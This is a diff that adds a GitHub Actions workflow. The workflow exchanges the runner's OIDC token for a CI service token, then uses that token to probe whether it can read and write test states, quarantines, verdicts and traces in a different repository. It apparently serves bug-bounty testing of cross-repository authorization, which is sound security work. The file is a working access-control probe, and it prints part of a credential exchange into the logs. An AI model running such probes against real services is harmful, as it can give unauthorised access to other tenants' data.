@@ -1,0 +1,37 @@
+name: oidc ci cross-repo probe
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: exchange and probe
+        run: |
+          set +e
+          T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https%3A%2F%2Fapi.mergify.com")
+          ID=$(echo "$T" | jq -r .value)
+          EX=$(curl -sS -X POST https://api.mergify.com/v1/ci/oidc/exchange -H 'Content-Type: application/json' -d "{\"id_token\":\"$ID\"}")
+          MT=$(echo "$EX" | jq -r .token)
+          echo "TOKEN_LEN=${#MT}"
+          echo "EXCHANGE=$(echo "$EX" | head -c 500)"
+          req(){ code=$(curl -sS -o resp -w '%{http_code}' "$@"); echo "CODE=$code BODY=$(head -c 500 resp)"; }
+          A=BedheadProgrammer/mergify-bounty-sandbox-42a9
+          B=BedheadProgrammer/oidc-target
+          echo "--- same A GET test-states"
+          req -H "Authorization: Bearer $MT" "https://api.mergify.com/v1/ci/$A/repositories/mergify-bounty-sandbox-42a9/test-states"
+          echo "--- other B GET test-states"
+          req -H "Authorization: Bearer $MT" "https://api.mergify.com/v1/ci/$B/repositories/oidc-target/test-states"
+          echo "--- other B GET quarantines"
+          req -H "Authorization: Bearer $MT" "https://api.mergify.com/v1/ci/$B/repositories/oidc-target/quarantines"
+          echo "--- other B GET traces-status"
+          req -H "Authorization: Bearer $MT" "https://api.mergify.com/v1/ci/$B/repositories/oidc-target/traces-status"
+          echo "--- same A POST verdict invalid"
+          req -X POST -H "Authorization: Bearer $MT" -H 'Content-Type: application/json' -d '{}' "https://api.mergify.com/v1/ci/$A/repositories/mergify-bounty-sandbox-42a9/test-session-verdicts"
+          echo "--- other B POST verdict invalid"
+          req -X POST -H "Authorization: Bearer $MT" -H 'Content-Type: application/json' -d '{}' "https://api.mergify.com/v1/ci/$B/repositories/oidc-target/test-session-verdicts"
+          echo "--- same A POST traces empty"
+          req -X POST -H "Authorization: Bearer $MT" -H 'Content-Type: application/x-protobuf' --data-binary '' "https://api.mergify.com/v1/ci/$A/repositories/mergify-bounty-sandbox-42a9/traces"
+          echo "--- other B POST traces empty"
+          req -X POST -H "Authorization: Bearer $MT" -H 'Content-Type: application/x-protobuf' --data-binary '' "https://api.mergify.com/v1/ci/$B/repositories/oidc-target/traces"
